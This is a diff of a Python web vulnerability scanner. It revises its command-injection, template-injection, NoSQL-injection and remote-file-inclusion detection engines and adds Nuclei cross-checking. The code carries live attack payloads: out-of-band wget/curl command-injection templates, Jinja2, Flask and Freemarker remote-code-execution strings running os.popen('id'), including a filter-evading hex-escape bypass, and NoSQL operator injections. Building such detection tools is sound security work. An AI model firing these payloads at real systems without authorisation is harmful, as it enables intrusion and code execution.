-                # 对 loopback 类目标按需自建，不改变编排层既有行为。
                 maybe_enable_local_oob_for_target(url)
             except Exception:  # noqa: BLE001
                 pass
@@ -1994,8 +1947,6 @@ class CMDIEngine(BaseEngine):
                 "&& wget -q -O- {OBS_HTTP}",
                 "`curl -s {OBS_HTTP}`",
             ]
-            # 只用预留额度内的模板；额度 >=2 时取首尾两条（分隔符风格不同，
-            # 覆盖面比连取前两条更宽），额度为 1 时只取首条。
             if oob_slots >= 2 and len(_all_templates) >= 2:
                 templates = [_all_templates[0], _all_templates[-1]]
             else:
@@ -2035,7 +1986,6 @@ class CMDIEngine(BaseEngine):
         """
         import time as _time
 
-        # 2026-10-21：预算耗尽 ⇒ A/B 复核无从做起（物理慢段最后做），直接放弃。
         if deadline is not None and _budget_remaining(deadline) <= 0:
             self.log_debug(f"命令注入 A/B 复核预算耗尽（{param}），跳过")
             return False, [], 0.0
@@ -2053,7 +2003,7 @@ class CMDIEngine(BaseEngine):
                     no_retry=True
                 )
             except Exception:  # noqa: BLE001
-                pass  # 超时也计入"慢"
+                pass  # Timeout is also counted as 'slow'
             slow_times.append(_time.time() - t0)
 
         zero_payload = re.sub(r'(?i)sleep\s+\d+', 'sleep 0', payload)
@@ -2207,8 +2157,7 @@ class SSTIEngine(BaseEngine):
         ('${"7"*7}', "7777777", "Mako字符串乘法"),
     ]
 
-    # A4 二次复核对：用不同算式（1337*2→2674）排除“页面本就含该数字”的巧合误报。
-    # 按 payload 前缀匹配对应语法形式；顺序敏感（"{{" 必须在 "{" 之前）。
+    # Match corresponding syntax form by payload prefix; order-sensitive ("{{" must be before "{").
     L1_VERIFY_PAIRS = [
         ("{{", "{{1337*2}}", "2674"),
         ("${", "${1337*2}", "2674"),
@@ -2239,7 +2188,6 @@ class SSTIEngine(BaseEngine):
         ("{{ ''.__class__.__mro__[1].__subclasses__() }}", "subprocess", "Jinja2 RCE(subclasses)"),
         ("{{ request.application.__self__._get_data_for_json.__globals__['json'].loads }}", "json", "Flask RCE"),
         ("{{ url_for.__globals__.os.popen('id').read() }}", "uid=", "Flask url_for RCE"),
-        # 沙箱/黑名单多态绕过：属性名 hex 转义绕过 __globals__ 词过滤（A3 多态变形）
         ("{{ request|attr('application')|attr('\x5f\x5fglobal\x5f\x5f')|attr('os')|attr('popen')('id')|attr('read')() }}", "uid=", "Jinja2 RCE(hex-attr bypass)"),
         ("{{ lipsum.__globals__['os'].popen('id').read() }}", "uid=", "Jinja2 RCE(lipsum)"),
         # --- Twig (PHP / Symfony) ---
@@ -2257,10 +2205,114 @@ class SSTIEngine(BaseEngine):
         ("${" + '"'.join(["new", "java.lang.Runtime.getRuntime().exec('id')"]) + "}", "Runtime", "Freemarker RCE"),
     ]
 
-    # L0 回显探针（2026-09-15）：SSTI 成立的前提是"用户输入被渲染进响应"。
-    # 纯字母数字 marker 经任何模板/编码/净化处理后仍应原样回显；无回显 = 本参数
-    # 走不到模板渲染层，直接跳过 L1/L2（对 500 错误页/固定页从 21 发降到 1 发）。
+    # L0 echo probe (2026-09-15): The premise of SSTI is that 'user input is rendered into the response'.
     L0_PROBE_MARKER = "vcz9q2m7k"
+
+    #: 模式C（只追加不替代，2026-11-22 接线）：nuclei twig-php-ssti 与引擎 L1 是
+    #: **同一事实**（算术带内回显：模板送 {{1337*1338}} 期待 1788906，引擎送
+    #: {{7*7}} 期待 49，都是“响应体出现表达式计算结果”）。
+    #: 覆盖面严格窄于引擎：模板只覆盖 Twig + 固定参数 search_key + 固定路径
+    #: /search；引擎覆盖 16 种模板引擎 + L2 配置泄露 + L3 RCE 实锤
+    #: ⇒ 只能背书（补工具出处），不能替代（不闭嘴、不改档位、不新增条目）。
+    #: dast/vulnerabilities/ssti/ 共 24 个文件需 -dast 才执行，生产链从不传
+    #: ⇒ 恒不执行，不作背书。
+    NUCLEI_TEMPLATE_IDS = ("twig-php-ssti",)
+    NUCLEI_REQUIRED_SLICES = ("severity:critical,high",)
+    _TOOL_BACKING_TYPE_PREFIX = "SSTI-L1算术检测"
+
+    @staticmethod
+    def _split_matched(matched: str) -> Tuple[str, str]:
+        """把 nuclei 的 matched-at 拆成（小写 path, 首个 query 参数名）。"""
+        try:
+            from urllib.parse import urlsplit, parse_qsl
+        except Exception:  # noqa: BLE001 - 解析失败按“非同一事实”处理
+            return ("", "")
+        try:
+            _sp = urlsplit(str(matched or ""))
+            _qs = parse_qsl(_sp.query, keep_blank_values=True)
+        except Exception:  # noqa: BLE001
+            return ("", "")
+        _path = (_sp.path or "/").rstrip("/") or "/"
+        return (_path.lower(), str(_qs[0][0]) if _qs else "")
+
+    #: 模式C 模板 twig-php-ssti 用的是 Twig 的 {{ }} 语法 ⇒ 只有引擎命中的
+    #: **同族载荷**（双大括号家族：Jinja2 / Twig / Nunjucks）才可能同一事实；
+    #: Freemarker/Velocity/Smarty/Mako/ERB 等其它语法族不是同一事实（不背书）。
+    _TOOL_BACKING_FAMILY_TOKENS = ("Jinja2", "Twig", "Nunjucks")
+
+    def _tool_hit_same_fact(self, hit: Dict, url: str, param: str, engine_label: str) -> bool:
+        """工具命中是否与引擎 L1 结论是同一事实（**端点级**：同一路径 + 同族语法）。
+
+        2026-11-22 放宽（审计结论）：twig-php-ssti 恒打 /search?search_key=，
+        而引擎的 param 是站点真实参数名 ⇒「参数名相同」在实践中恒不成立
+        （事实性死接线）。nuclei 的 url 字段只有 host，路径与参数都在
+        matched-at 里（cve_nuclei.py:713-717）⇒ 只能按 matched 归一化后
+        按**路径**（同一端点）比对；参数名差异写进证据串，不作为否决条件。
+        """
+        if not hit:
+            return False
+        _label = str(engine_label or "")
+        if not any(_tok in _label for _tok in self._TOOL_BACKING_FAMILY_TOKENS):
+            return False
+        _t_path, _t_param = self._split_matched(hit.get("parameter") or hit.get("matched") or "")
+        if not _t_path:
+            return False
+        try:
+            from urllib.parse import urlsplit
+            _e_path = (urlsplit(str(url or "")).path or "/").rstrip("/") or "/"
+        except Exception:  # noqa: BLE001
+            return False
+        return _t_path == _e_path.lower()
+
+    def _apply_tool_backing_ssti(
+        self,
+        finding: Optional[Dict],
+        url: str,
+        param: str,
+        target: str = "",
+    ) -> Optional[Dict]:
+        """模式C背书：twig-php-ssti 独立命中同一事实 ⇒ 给引擎 L1 行补工具出处。
+
+        口径（与 core/tool_judges.py 三态、docs/ENGINE_TOOL_JUDGE_POLICY.md §4.6.2 一致）：
+        · 只背书，不替代：不改 severity / type / confidence，不新增工具独有条目；
+        · 工具没跑过（None）或没命中同一事实 ⇒ 原样返回（绝不闭嘴）；
+        · 零新增网络请求：只读共享命中索引。
+        """
+        if not finding:
+            return finding
+        if not str(finding.get("type") or "").startswith(self._TOOL_BACKING_TYPE_PREFIX):
+            return finding
+        if not finding.get("calc_verified"):
+            # 只给引擎自己二次复核过的强证据行背书：避免把弱证据行标成工具结论，
+            # 从而脱离 growth/bridges.py 的自研误报抑制账本。
+            return finding
+        try:
+            from vulnclaw.core.tool_judges import tool_upgrades
+            _hits = tool_upgrades(target or url,
+                                  template_any=self.NUCLEI_TEMPLATE_IDS,
+                                  require_slices=self.NUCLEI_REQUIRED_SLICES,
+                                  type_prefix="Nuclei", source="nuclei")
+        except Exception as _tb:  # noqa: BLE001 - 背书失败不得影响引擎结论
+            self.log_debug(f"SSTI 工具背书查询失败（忽略）: {_tb}")
+            return finding
+        for _hit in _hits or []:
+            _label = str(finding.get("engine") or finding.get("template_engine") or "")
+            if not self._tool_hit_same_fact(_hit, url, param, _label):
+                continue
+            finding["judged_by"] = str(_hit.get("judged_by") or "tool:nuclei")
+            finding["template_id"] = str(_hit.get("template_id") or "twig-php-ssti")
+            finding["tool_severity"] = str(_hit.get("severity") or "")
+            _t_path2, _t_param2 = self._split_matched(_hit.get("parameter") or _hit.get("matched") or "")
+            _param_note = ("同参数" if (_t_param2 and _t_param2 == str(param or ""))
+                           else f"模板固定参数 {_t_param2 or '-'}")
+            finding["tool_endorsement_scope"] = "same-endpoint"
+            finding["evidence"] = (
+                str(finding.get("evidence") or "")
+                + f"；工具模板 twig-php-ssti 独立命中同一事实（模板档位 {finding['tool_severity']}，"
+                  f"同路径 {_param_note} 算术带内回显；引擎参数 {param or '-'}）"
+            )
+            break
+        return finding
 
     async def _check_reflection_gate(
         self,
@@ -2286,11 +2338,8 @@ class SSTIEngine(BaseEngine):
             return False
         attack_url = build_attack_url(url, param, self.L0_PROBE_MARKER, parsed_query)
         try:
-            # 2026-10-18 P0：门禁探针是**证据观测请求**，必须绕开 http_dedup_should_skip。
-            # 真实扫描里 _fetch_normal_response（phases_executor.py:2474）已先取过基线，
-            # 同 (method,url,body) 的探针会命中 http_dedup_ttl_s=600s TTL 被换成
-            # '[REQUEST-DEDUPLICATED]' 哨兵 ⇒ status=0 + 36 字符正文 ⇒ 门禁判 False ⇒
-            # check() 在 L0 处 0.0s 返回（coverage.json 后段全 0.0 即此）。
+            # 2026-10-18 P0: Access control probe is an 'Evidence Observation Request', must bypass http_dedup_should_skip.
+            # '[REQUEST-DEDUPLICATED]' Sentinel ⇒ status=0 + 36 characters of text ⇒ Access control judged False ⇒
             resp = await async_get(
                 attack_url, session=session, no_retry=True, no_dedup=True,
                 timeout=_converge_timeout(settings.timeout, _budget_remaining(_deadline)),
@@ -2323,10 +2372,6 @@ class SSTIEngine(BaseEngine):
         compliant = kwargs.get('compliant', False)
         kwargs.get('is_static', False)
 
-        # 2026-10-22（R24 FN 修复）：统一预算口径 —— 与 SQLi/CMDI/NoSQL 一致（见文件头注释）。
-        # SSTI 曾是最后一个不感知 deadline 的注入引擎：L0(1 发) + L1(10 发) + 二次复核(1 发)
-        # + L2(11 发) + L3(17 发) 固定串行发包，每发 timeout=settings.timeout(30s)，在编排层
-        # 下发的 76.5s 引擎预算下必然跑到一半被外层 wait_for 整份砍掉 ⇒ /ssti 端点零 finding。
         _deadline = _resolve_deadline(kwargs)
 
         def _budget_left() -> float:
@@ -2341,7 +2386,7 @@ class SSTIEngine(BaseEngine):
         if detected_engines:
             self.log_info(f"检测到模板引擎: {', '.join(detected_engines)}")
 
-        # L0 门禁：探针不回显 → 输入到不了渲染层，SSTI 不可能成立，跳过 L1/L2 盲打
+        # L0 Access control: probe does not echo → Input cannot reach the rendering layer, SSTI cannot occur, skip L1/L2 brute force
         if not await self._check_reflection_gate(
             url, param, parsed_query, session, normal_text, _deadline=_deadline
         ):
@@ -2354,6 +2399,8 @@ class SSTIEngine(BaseEngine):
         )
         if l1_result:
             l1_result['stage'] = 'L1'
+            # 模式C（2026-11-22）：同事实时给 L1 行补工具出处（不改档位、不闭嘴）。
+            l1_result = self._apply_tool_backing_ssti(l1_result, url, param, target=str(url))
 
         l2_result = await self._check_l2(
             url, param, normal_resp, parsed_query, session, compliant,
@@ -2362,8 +2409,6 @@ class SSTIEngine(BaseEngine):
         if l2_result:
             l2_result['stage'] = 'L2'
 
-        # RCE 升级：仅当 L1/L2 已确认注入 或 正常响应已暴露引擎签名时，才尝试 RCE 实锤，
-        # 避免对任意参数盲打 RCE payload（A3：SSTI RCE 实锤与严重度升级）。
         injection_suspected = bool(l1_result or l2_result or detected_engines)
         if injection_suspected and _budget_left() > _BUDGET_MIN_VIABLE_S:
             l3_result = await self._check_l3(
@@ -2394,7 +2439,6 @@ class SSTIEngine(BaseEngine):
         compliant: bool,
         _deadline: Optional[float] = None,
     ) -> Optional[Dict]:
-        # 2026-10-22（R24b）：把本轮 deadline 存到实例上，供 try_waf_bypass 覆写按预算收敛。
         self._ssti_deadline = _deadline
         for payload, expected, engine in self.L1_PAYLOADS:
             if _budget_remaining(_deadline) <= 0:
@@ -2465,14 +2509,7 @@ class SSTIEngine(BaseEngine):
                             'template_engine': engine,
                         }
                     elif not is_in_normal_response and len(text) < 500:
-                        # 2026-11-08：此处原先直接写 `context_verified: True` —— 但这条分支
-                        # 恰恰是「**模板上下文没有验证通过**」才走到的（上面的 if 已排除）。
-                        # 把未做的事标成已验证，就是伪造自证：下游网关按该标记放行，
-                        # 人工看一眼才发现「49」只是个巧合。
-                        # 现在：老实标 context_verified=False，并且**必须**补一次不同算式的
-                        # 二次复核（_verify_calc：{{1337*2}}→2674）。复核通过才是 medium/high，
-                        # 复核不过只给 Low + needs_manual —— 单次「响应里有 49」在真实站点上
-                        # 完全可能来自价格、计数、分页等无关数字。
+                        # Currently: honestly mark context_verified=False, and **must** perform a different calculation once.
                         calc_verified = await self._verify_calc(
                             payload, url, param, parsed_query, session, compliant,
                             _deadline=_deadline,
@@ -2565,11 +2602,6 @@ class SSTIEngine(BaseEngine):
                 return True
         return False
 
-    # 2026-10-22（R24b）：WAF 绕过纳入引擎预算的最小门槛（秒）。
-    # BaseEngine.try_waf_bypass 的预算从**它自己**起算，且链内每发 safe_request 固定
-    # timeout=30s（base.py:1119）——单发就能吃掉 30s，完全无视本引擎剩余预算，是 SSTI
-    # 段里最后一个未被收敛的出口（剩余 2s 时仍可能再挂 30s ⇒ 越过外层 wait_for ⇒ 整份
-    # 结果被丢弃）。剩余预算低于此值时干脆不做绕过。
     WAF_BYPASS_MIN_BUDGET_S = 5.0
 
     async def try_waf_bypass(
@@ -2597,7 +2629,7 @@ class SSTIEngine(BaseEngine):
                 timeout=_converge_timeout(_cap, _left),
             )
         except asyncio.TimeoutError:
-            # 超时＝本轮绕过失败：写入基类的失败记忆，避免后续 payload 反复重试同一条长链。
+            # Timeout = this round bypass failed: write the failure memory of the base class, avoid repeated retries of the same long chain in subsequent payloads.
             _failed = getattr(self, "_waf_bypass_failed", None)
             if isinstance(_failed, dict):
                 _failed[(url, param)] = time.time()
@@ -2635,9 +2667,6 @@ class SSTIEngine(BaseEngine):
                 )
                 status, text, _ = await _parse_response(resp)
 
-                # 短 expected（如 ${.lang} -> "en"）过于泛化：Forbidden/rendered 等
-                # 任何含 "en" 的响应都会误判为 L2 配置泄露。expected 长度 <3 时
-                # 要求响应主体即该值（真实求值场景响应就是计算结果本身）。
                 if expected in text and len(text) < 10000 and (
                     len(expected) >= 3 or text.strip().lower() == expected.lower()
                 ):
@@ -2687,11 +2716,9 @@ class SSTIEngine(BaseEngine):
                 )
                 status, text, _ = await _parse_response(resp)
 
-                # 反射失真防护（2026-09-09）：模板把 payload 原样回显时，响应必然
-                # 含 payload 全文与其中任意外键子串（如 'json'/'uid='），不能当作
-                # 命令执行成功。必须排除"payload 原文被回显"的候选，避免 L3 假实锤
-                # 短路真实的 L1 算术确认（真扫描实证：local_lab /ssti 被误判 RCE）。
-                if expected in text and payload not in text:
+                # Command execution successful. Must exclude candidates with 'payload original echoed back' to avoid L3 false confirmation.
+                if (expected in text and payload not in text
+                        and find_signature_outside_payload(text, [expected], payload)):
                     return {
                         'url': url,
                         'parameter': param,
@@ -2796,18 +2823,7 @@ class NoSQLEngine(BaseEngine):
         ('" OR "1"="1', "SQL风格-双引号"),
     ]
 
-    #: NoSQL **数据库错误**特征。
-    #: ⚠️ 2026-10-28 靶场实测：原清单里有 `'$ne', '$gt', '$regex', '$where',
-    #: '$or', '$and'` —— 这些是**我们自己的 payload 原文**，不是错误特征！
-    #: 目标页面只要把参数**回显**出来（`<pre>file: {"$ne": ""}</pre>`），
-    #: 就会命中 ⇒ 判 `NoSQL注入`（engine_confidence=高）。
-    #: 这是最强形式的恒真判据：**把 payload 当成证据**。
-    #: 实测（hard_lab）：`/input_xss`、`/double_encode`、`/lfi_bypass` 三个
-    #: 完全不相关的端点全被报成 NoSQL 注入。
-    #: 同理删掉了 `'mongo'`（裸词，任何含 mongo 字样的页面都会命中）、
-    #: `'TypeError'` / `'ReferenceError'` / `'SyntaxError'`（前端 JS 控制台错误
-    #: 会被回显在部分页面上，与数据库无关）。
-    #: 保留的都是**只可能来自数据库引擎**的短语。
+    #: Only keep phrases that **may only come from the database engine**.
     NOSQL_ERROR_INDICATORS = [
         'MongoError', 'MongoServerError', 'BSONTypeError',
         'unknown top level operator', 'unknown operator:',
@@ -2830,7 +2846,7 @@ class NoSQLEngine(BaseEngine):
         session,
         **kwargs
     ) -> Optional[Dict]:
-        # 2026-10-21：统一预算口径（见文件头注释）——入口预算门 + 每请求超时收敛。
+        # 2026-10-21: Unified budget approach (see header comments) - entry budget gate + timeout convergence per request
         _deadline = _resolve_deadline(kwargs)
 
         def _budget_left() -> float:
@@ -2849,8 +2865,6 @@ class NoSQLEngine(BaseEngine):
         compliant = kwargs.get('compliant', False)
         is_static = kwargs.get('is_static', False)
 
-        # 2026-10-21：目标类型探测属**前期成本**阶段（_is_nosql_target 恒 True）——
-        # 预算不足时跳过它，不改变判据，只省请求。
         if _budget_left() >= _BUDGET_RESERVE_S:
             if not await self._is_nosql_target(url, session):
                 self.log_debug(f"目标 {url} 不像 NoSQL 接口，跳过检测")
@@ -2860,11 +2874,8 @@ class NoSQLEngine(BaseEngine):
         if is_static:
             payloads = payloads[:8]
 
-        # 2026-10-21：已确认的 finding 存局部变量，break 后统一 return。
         _confirmed: Optional[Dict] = None
 
-        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
-        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
         _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
         _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
 
@@ -2872,7 +2883,6 @@ class NoSQLEngine(BaseEngine):
             _fam = _payload_families[_idx]
             if _waf_tracker.exhausted(_fam):
                 continue
-            # 2026-10-21：主循环预算门 —— 预算耗尽 break，已确认结果照样带回。
             if _budget_left() <= 0:
                 self.log_debug(f"主 payload 循环预算耗尽（{param}），提前收口并返回已确认结果")
                 break
@@ -2893,15 +2903,13 @@ class NoSQLEngine(BaseEngine):
                 else:
                     attack_status, attack_text = attack_resp.status, await attack_resp.text()
 
-                # 准确率修复：服务器错误/限流/连接失败与 payload 无关，跳过
-                # 例外（2026-10-30 poc_meta_lab 实测）：5xx 且响应已含 NoSQL 报错特征时，
-                # 500 恰恰是**注入触发的数据库错误页**，不是"目标不稳定"——
-                # `/api/nosql?q=$gt` → 500 `unknown operator: $gt`，裸 continue ⇒ 该端点恒 0 finding。
-                # 口径与 sqli 主循环（本文件 ~853）一致：含报错特征 → 继续走下方报错注入判定。
-                # 仅 status 0/429（连接级失败，无响应体可判）仍按不稳定跳过。
+                # Accuracy fix: server error/throttling/connection failure unrelated to payload, skip.
+                # Exception (2026-10-30 poc_meta_lab testing): 5xx and response contains NoSQL error features when,
+                # Scope consistent with sqli main loop (this file ~853): contains error features → continue with below error injection judgment.
+                # Only status 0/429 (connection-level failure, no response body to judge) still skip as unstable.
                 if attack_status in (0, 429) or attack_status >= 500:
                     if attack_status >= 500 and self._has_nosql_error(attack_text):
-                        pass  # 含 NoSQL 报错特征 → 继续走下方报错注入判定
+                        pass  # Contains NoSQL error features → continue with below error injection judgment.
                     else:
                         self.log_debug(f"攻击响应不稳定 (状态码 {attack_status})，跳过 payload: {payload[:30]}")
                         continue
@@ -2915,7 +2923,6 @@ class NoSQLEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
                     _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
                     if _action == 'skip_family':
                         self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
@@ -2961,22 +2968,8 @@ class NoSQLEngine(BaseEngine):
                     (attack_status, self.strip_payload_reflection(attack_text, payload), {}),
                     threshold=0.15
                 )
-                # ⚠️ 2026-10-28 靶场实测：此处原本是 `if has_diff:` 就报
-                # `NoSQL注入-疑似`。**这是恒真判据**（threshold=0.15 太低）：
-                # 向任意参数注入 `{"$ne": ""}`，只要目标页面把该参数回显出来，
-                # 响应长度就必然变化。
-                # 更糟的是 `strip_payload_reflection` 剥不掉 **HTML 实体编码**后的
-                # 回显（`value="{&quot;$ne&quot;: &quot;&quot;}"` 原文已被转义），
-                # 于是"反射"被当成了"注入效果"。
-                # 实测后果（hard_lab，9 个 GT 端点）：9 条类型错判里 **4 条是 NoSQL**，
-                # 包括 `/input_xss?q=`、`/ssrf?url=`、`/lfi_bypass?file=`、
-                # `/double_encode?q=` —— 全是不相关的端点。
                 #
-                # 现在：长度变化**只能**作为"值得继续验证"的信号，
-                # 必须另有 NoSQL 专属证据才判"疑似"：
-                #   ① 响应里出现 MongoDB/CouchDB 的**错误特征**（走了上面的分支）；
-                #   ② 或响应出现**结构性**变化（如 JSON 里多了/少了 key），
-                #      而不是纯长度差。
+                # Must have NoSQL exclusive evidence to judge 'suspicious':
                 _struct = self._nosql_structural_change(normal_resp, attack_text)
                 if has_diff and _struct:
                     _confirmed = {
@@ -3001,7 +2994,6 @@ class NoSQLEngine(BaseEngine):
             except Exception as e:  # noqa: BLE001
                 self.log_debug(f"NoSQL 检测异常 {param}: {e}")
 
-        # 2026-10-21：预算耗尽 break 后**返回已确认的 finding**（不再整份丢弃）。
         return _confirmed
 
     async def _is_nosql_target(self, url: str, session) -> bool:
@@ -3024,10 +3016,7 @@ class NoSQLEngine(BaseEngine):
 
         return True
 
-    #: NoSQL 注入会造成的**结构性**信号（不是长度差）。
-    #: 为什么不用"长度变化"：任何回显都会改变长度 —— 恒真判据。
     _NOSQL_STRUCT_SIGNS = (
-        # MongoDB / CouchDB 错误特征（引擎侧泄露）
         "MongoError", "MongoServerError", "BSONTypeError",
         "unknown top level operator", "unknown operator",
         "Cannot apply $", "BadValue", "CastError",
@@ -3053,12 +3042,10 @@ class NoSQLEngine(BaseEngine):
           ② JSON 响应的 **key 集合**发生变化（说明查询语义被改变）。
         """
         bexp = str(attack_text or "")
-        # ① 引擎错误特征（最强证据）
         for sign in self._NOSQL_STRUCT_SIGNS:
             if sign.lower() in bexp.lower():
                 return "db_error:%s" % sign[:40]
 
-        # ② JSON 结构变化：只在两边都像 JSON 时才比 key 集合
         try:
             import json as _json
 
@@ -3068,7 +3055,7 @@ class NoSQLEngine(BaseEngine):
                     return None
                 try:
                     obj = _json.loads(s)
-                except Exception:  # noqa: BLE001 - 注入探测容错：单请求异常跳过该 payload，继续下一族
+                except Exception:  # noqa: BLE001 - Fault tolerance for injection detection: Skip this payload on single request exception, proceed to next group
                     return None
 
                 def _walk(o, out, depth=0):
@@ -3094,7 +3081,7 @@ class NoSQLEngine(BaseEngine):
                 if added or removed:
                     return "json_keys:+%s/-%s" % (",".join(added) or "-",
                                                   ",".join(removed) or "-")
-        except Exception:  # noqa: BLE001 - 结构比较失败不升级判定
+        except Exception:  # noqa: BLE001 - Structure comparison failure does not upgrade judgment.
             pass
         return ""
 
@@ -3121,7 +3108,6 @@ class NoSQLEngine(BaseEngine):
 
 
 # ============================================================
-# RFIEngine（远程文件包含）
 # ============================================================
 class RFIEngine(BaseEngine):
     """远程文件包含（RFI）检测引擎
@@ -3149,7 +3135,6 @@ class RFIEngine(BaseEngine):
         ("https://rfi-probe-nonexistent-7f3a.invalid/x.php", "HTTPS远程URL探测"),
     ]
 
-    # 后端尝试包含远程资源时的错误签名（出现即证明 allow_url_include 生效）
     RFI_ERROR_SIGNATURES = [
         "php_network_getaddresses",
         "getaddrinfo failed",
@@ -3177,7 +3162,7 @@ class RFIEngine(BaseEngine):
                     normal_resp = (resp[0], resp[1] if resp[1] else "", resp[2] if len(resp) > 2 else {})
                 else:
                     return None
-            except Exception:  # noqa: BLE001 - 基线响应取不到则该检测腿无结论，返回 None 不误报
+            except Exception:  # noqa: BLE001 - If baseline response is not accessible, no conclusion for this detection leg, return None to avoid false positives
                 return None
 
         normal_status = normal_resp[0]
@@ -3195,7 +3180,6 @@ class RFIEngine(BaseEngine):
                 error_hit = self._match_rfi_error(text)
 
                 if error_hit:
-                    # A/B 差异二次确认，进一步压低误报
                     has_diff, diff_ratio = self.has_response_diff(normal_resp, (status, text, {}))
                     if has_diff or status != normal_status:
                         return {
@@ -3211,7 +3195,6 @@ class RFIEngine(BaseEngine):
                             'description': f"{desc}: 后端尝试包含远程资源并出现网络错误",
                         }
 
-                # 无错误签名但响应显著变化 → 低置信度候选（交由验证阶段）
                 elif status in (500, 502, 503) and normal_status not in (500, 502, 503):
                     has_diff, diff_ratio = self.has_response_diff(normal_resp, (status, text, {}))
                     if has_diff and diff_ratio > 0.4:
@@ -3228,7 +3211,7 @@ class RFIEngine(BaseEngine):
                         }
             except asyncio.CancelledError:
                 raise
-            except Exception as e:  # noqa: BLE001 - 注入探测容错：单请求异常跳过该 payload，继续下一族
+            except Exception as e:  # noqa: BLE001 - Fault tolerance for injection detection: Skip this payload on single request exception, proceed to next group
                 self.log_debug(f"RFI 检测异常 {param}: {e}")
 
         return None
@@ -3239,7 +3222,6 @@ class RFIEngine(BaseEngine):
         text_lower = text.lower()
         for sig in self.RFI_ERROR_SIGNATURES:
             if sig in text_lower:
-                # 提取命中行作为证据
                 for line in text.split('\n'):
                     if sig in line.lower():
                         return line.strip()
